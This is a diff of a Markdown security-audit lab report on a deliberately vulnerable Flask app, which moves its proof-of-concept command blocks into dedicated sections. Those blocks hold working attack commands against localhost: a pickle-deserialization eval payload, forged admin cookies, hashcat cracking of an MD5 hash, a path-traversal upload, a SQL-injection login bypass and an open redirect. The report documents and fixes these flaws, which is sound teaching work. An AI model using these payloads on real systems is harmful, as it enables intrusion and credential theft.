@@ -454,13 +454,13 @@ Bandit's 12 alerts collapse into 6 real vulnerabilities, because several alerts 
 
 ---
 
-### 🐾 Step 1: Select the language and application
+### 🐾 Step 1: Selecting the language and application
 
 Python + Flask was chosen because it is widely used for web backends. The same flaw classes exist in Java (Spring, Android) and JavaScript (Node/Express).
 
 ---
 
-### 🐾 Step 2: Prepare the environment
+### 🐾 Step 2: Preparing the environment
 
 ```bash
 mkdir audit && cd audit
@@ -471,7 +471,7 @@ Put these files in the `audit` folder: `vulnerable_app.py`, `secure_app.py`, `ex
 
 ---
 
-### 🐾 Step 3: Run the static analyzer on the vulnerable app
+### 🐾 Step 3: Running the static analyzer on the vulnerable app
 
 ```bash
 bandit -r vulnerable_app.py -f txt -o bandit_before.txt
@@ -515,41 +515,6 @@ The 6 vulnerabilities these alerts represent.
 | A5 | **Weak password hashing** (unsalted MD5, crackable in seconds) | 4, 5, 7 | High | `admin` hash `0192023a7bbd73250516f069df18b500` equals `md5("admin123")` |
 | A6 | **Hard-coded secret key** (anyone with the source can forge session cookies) | 3 | High | `secret_key = "supersecret123"` at line 10 |
 
-* A3 command to use:
-
-````bash
-python - <<'EOF'
-import pickle, urllib.request
-
-class Evil:
-    def __reduce__(self):
-        return (eval, ("'RCE-' + str(40 + 2)",))
-
-req = urllib.request.Request("http://127.0.0.1:5000/restore", data=pickle.dumps(Evil()))
-print(urllib.request.urlopen(req).read())
-EOF
-````
-
-* A5 commands to use :
-
-````bash
-B=http://127.0.0.1:5000
-curl -s -b "is_admin=1" $B/admin/users
-````
-
-Compare the hash value obtained to the result of :
-
-````bash
-echo -n "admin123" | md5sum
-````
-
-OR guess by brute-force attack:
-
-````bash
-echo '0192023a7bbd73250516f069df18b500' > hash.txt
-hashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt
-````
-
 **Reading the Bandit output:** alerts 1 and 2 are import-level warnings (Low); they point at risky modules, and the real danger is at the calls in alerts 9 and 10. Triage means grouping alerts like this, not counting them.
 
 ---
@@ -587,63 +552,6 @@ Bandit could not see these vulnerabilities because they are logic, access-contro
 | B9 | **No CSRF protection** on state-changing requests | 64–67 | CWE-352 · A01 | Medium | State-change review | `curl -X POST $B/note -d "body=hello"` accepted with no token |
 | B10 | **Open redirect** via `?next=` | 46 | CWE-601 · A01 | Medium | Redirect sink review | `curl -i -X POST "$B/login?next=https://evil.example" …` → `Location: https://evil.example` |
 | B11 | **Session and hardening gaps**: no `session.clear()` at login (fixation), cookies without `Secure`/`SameSite`, username echoed in the error message (line 47), no security headers | 45–47, config | CWE-384/1004/209 · A05/A07 | Medium | Session and response review | Inspect `Set-Cookie` and response headers; error text reflects the username |
-
-To prove B4 :
-
-````bash
-echo "x" > x.txt
-curl -F "file=@x.txt;filename=../pwn.txt" $B/upload
-````
-
-Then we check 
-
-````bash
-ls uploads/pwn.txt      # should return : "No such file or directory"
-ls pwn.txt               # should list pwn.txt
-````
-
----
-
-For B6 :
-
-````bash
-B=http://127.0.0.1:5000
-
-# 1) Admin login (via SQLi bypass) and retaining the session cookie
-
-curl -s -c admin_cookies.txt -X POST $B/login \
-  --data-urlencode "username=admin' --" --data-urlencode "password=x" -o /dev/null
-
-# 2) The admin creates a "confidential" note
-
-curl -s -b admin_cookies.txt -X POST $B/note --data-urlencode "body=ADMIN-SECRET-NOTE"
-
-# 3) ANYONE—without cookies, without needing to log in—can read the note by its number
-
-curl -s $B/note/1
-````
-
-For B7 :
-
-````bash
-B=http://127.0.0.1:5000
-curl -i -X POST $B/login --data-urlencode "username=admin" --data-urlencode "password=admin123"
-````
-
-For B10 :
-
-````bash
-B=http://127.0.0.1:5000
-curl -i -X POST "$B/login?next=https://evil.example" \
-  --data-urlencode "username=admin" --data-urlencode "password=admin123"
-````
-
-For B11 :
-
-````bash
-B=http://127.0.0.1:5000
-curl -s -X POST $B/login --data-urlencode "username=bob" --data-urlencode "password=mauvais"
-````
 
 ---
 
@@ -720,10 +628,6 @@ curl -s http://127.0.0.1:5000/search?q=test
 
 If cat server.log shows `Running on http://127.0.0.1:5000` with no error, and curl returns `<h1>Results for test</h1>`, the server is running well and you are good to go !
 
-Then run the commands listed with each finding (discovered by Bandit and discovered manually). 
-
-Stop the server afterwards (`pkill -f vulnerable_app.py`).
-
 ---
 
 ![2_vulnerable_1.png](/Task3/screenshots/2_vulnerable_1.png)
@@ -738,7 +642,50 @@ Stop the server afterwards (`pkill -f vulnerable_app.py`).
 
 ---
 
+Then run the commands listed with each finding (discovered by Bandit and discovered manually). 
+
+To stop the server afterwards `pkill -f vulnerable_app.py`.
+
+---
+
 ### Proof of concept for Bandit findings
+
+**Additional commands details**
+
+* A3 command to use:
+
+````bash
+python - <<'EOF'
+import pickle, urllib.request
+
+class Evil:
+    def __reduce__(self):
+        return (eval, ("'RCE-' + str(40 + 2)",))
+
+req = urllib.request.Request("http://127.0.0.1:5000/restore", data=pickle.dumps(Evil()))
+print(urllib.request.urlopen(req).read())
+EOF
+````
+
+* A5 commands to use :
+
+````bash
+B=http://127.0.0.1:5000
+curl -s -b "is_admin=1" $B/admin/users
+````
+
+Compare the hash value obtained to the result of :
+
+````bash
+echo -n "admin123" | md5sum
+````
+
+OR guess by brute-force attack:
+
+````bash
+echo '0192023a7bbd73250516f069df18b500' > hash.txt
+hashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt
+````
 
 ---
 
@@ -759,6 +706,65 @@ Stop the server afterwards (`pkill -f vulnerable_app.py`).
 ---
 
 ### Proof of concept for manual findings
+
+**Additional commands details**
+
+To prove B4 :
+
+````bash
+echo "x" > x.txt
+curl -F "file=@x.txt;filename=../pwn.txt" $B/upload
+````
+
+Then we check 
+
+````bash
+ls uploads/pwn.txt      # should return : "No such file or directory"
+ls pwn.txt               # should list pwn.txt
+````
+
+---
+
+For B6 :
+
+````bash
+B=http://127.0.0.1:5000
+
+# 1) Admin login (via SQLi bypass) and retaining the session cookie
+
+curl -s -c admin_cookies.txt -X POST $B/login \
+  --data-urlencode "username=admin' --" --data-urlencode "password=x" -o /dev/null
+
+# 2) The admin creates a "confidential" note
+
+curl -s -b admin_cookies.txt -X POST $B/note --data-urlencode "body=ADMIN-SECRET-NOTE"
+
+# 3) ANYONE—without cookies, without needing to log in—can read the note by its number
+
+curl -s $B/note/1
+````
+
+For B7 :
+
+````bash
+B=http://127.0.0.1:5000
+curl -i -X POST $B/login --data-urlencode "username=admin" --data-urlencode "password=admin123"
+````
+
+For B10 :
+
+````bash
+B=http://127.0.0.1:5000
+curl -i -X POST "$B/login?next=https://evil.example" \
+  --data-urlencode "username=admin" --data-urlencode "password=admin123"
+````
+
+For B11 :
+
+````bash
+B=http://127.0.0.1:5000
+curl -s -X POST $B/login --data-urlencode "username=bob" --data-urlencode "password=mauvais"
+````
 
 ---
 
@@ -834,7 +840,7 @@ Stop the server afterwards (`pkill -f vulnerable_app.py`).
 
 ---
 
-### 🐾 Step 6: Run the automated exploit comparison
+### 🐾 Step 6: Running the automated exploit comparison
 
 ```bash
 python exploit_tests.py
@@ -849,13 +855,13 @@ Suggested workflow: the security team commits or attaches the report with the fi
 
 ---
 
-### 🐾 Step 7: Fix the code
+### 🐾 Step 7: Fixing the code
 
 Apply the remediations in section 5 (already implemented in `secure_app.py`).
 
 ---
 
-### 🐾 Step 8: Re-scan and re-test
+### 🐾 Step 8: Re-scanning and re-testing
 
 ```bash
 bandit -r secure_app.py -f txt -o bandit_after.txt
@@ -871,7 +877,7 @@ python secure_app.py
 
 ---
 
-### 🐾 Step 9: Document
+### 🐾 Step 9: Documentation
 
 Record for each finding: description, location, CWE/OWASP category, severity, how it was found, proof of concept, fix, and verification result (included in steps 3 and 4 of this report).
 
